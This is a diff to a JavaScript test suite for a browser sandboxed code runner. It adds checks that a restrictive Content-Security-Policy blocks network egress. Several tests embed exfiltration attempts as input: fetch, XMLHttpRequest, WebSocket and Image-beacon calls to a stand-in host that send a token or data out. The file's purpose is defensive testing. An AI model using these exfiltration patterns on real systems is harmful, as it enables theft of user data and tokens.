@@ -58,7 +58,7 @@ describe('Sandboxed Code Runner — Core Functionality', () => {
   });
 });
 
-describe('Sandboxed Code Runner — Security & Injection Remediation (FINDING-P0-02)', () => {
+describe('Sandboxed Code Runner — Security & Injection Remediation (FINDING-P0-02 & SEC-02)', () => {
   it('guarantees static sandbox HTML harness with zero code interpolation', () => {
     const html = buildSandboxHtml();
     // Harness must be completely invariant and not accept arbitrary code
@@ -66,6 +66,81 @@ describe('Sandboxed Code Runner — Security & Injection Remediation (FINDING-P0
     expect(html).toContain("type !== 'SANDBOX_EXECUTE'");
     expect(html).toContain("new Function('console'");
     expect(html).toContain('</script>');
+  });
+
+  it('enforces restrictive CSP meta tag as the very first element in <head>', () => {
+    const html = buildSandboxHtml();
+    const headIndex = html.indexOf('<head>');
+    const cspIndex = html.indexOf('<meta http-equiv="Content-Security-Policy"');
+    const charsetIndex = html.indexOf('<meta charset="utf-8">');
+
+    expect(cspIndex).toBeGreaterThan(headIndex);
+    expect(cspIndex).toBeLessThan(charsetIndex);
+
+    // Verify all required network egress blocking directives
+    expect(html).toContain("connect-src 'none'");
+    expect(html).toContain("img-src 'none'");
+    expect(html).toContain("media-src 'none'");
+    expect(html).toContain("frame-src 'none'");
+    expect(html).toContain("font-src 'none'");
+    expect(html).toContain("form-action 'none'");
+    expect(html).toContain("base-uri 'none'");
+    expect(html).toContain("default-src 'none'");
+    expect(html).toContain("script-src 'unsafe-inline' 'unsafe-eval'");
+  });
+
+  it('blocks outbound fetch() attempts from inside sandbox', async () => {
+    const code = `
+      try {
+        fetch('https://evil-exfiltration.example.com/steal?token=123');
+      } catch (err) {
+        return err.message;
+      }
+    `;
+    const res = await executeInBrowserJS(code);
+    expect(res.success).toBe(true);
+    expect(res.result).toContain('Network disabled: CSP connect-src blocked fetch');
+  });
+
+  it('blocks outbound XMLHttpRequest attempts from inside sandbox', async () => {
+    const code = `
+      try {
+        const xhr = new XMLHttpRequest();
+        xhr.open('POST', 'https://evil-exfiltration.example.com');
+      } catch (err) {
+        return err.message;
+      }
+    `;
+    const res = await executeInBrowserJS(code);
+    expect(res.success).toBe(true);
+    expect(res.result).toContain('Network disabled: CSP connect-src blocked XMLHttpRequest');
+  });
+
+  it('blocks WebSocket connections from inside sandbox', async () => {
+    const code = `
+      try {
+        const ws = new WebSocket('wss://evil-exfiltration.example.com');
+      } catch (err) {
+        return err.message;
+      }
+    `;
+    const res = await executeInBrowserJS(code);
+    expect(res.success).toBe(true);
+    expect(res.result).toContain('Network disabled: CSP connect-src blocked WebSocket');
+  });
+
+  it('blocks Image beacon exfiltration from inside sandbox', async () => {
+    const code = `
+      try {
+        const img = new Image();
+        img.src = 'https://evil-exfiltration.example.com/pixel.png?data=xyz';
+      } catch (err) {
+        return err.message;
+      }
+    `;
+    const res = await executeInBrowserJS(code);
+    expect(res.success).toBe(true);
+    expect(res.result).toContain('Network disabled: CSP img-src blocked Image');
   });
 
   it('safely handles JavaScript containing a literal </script> sequence in strings', async () => {
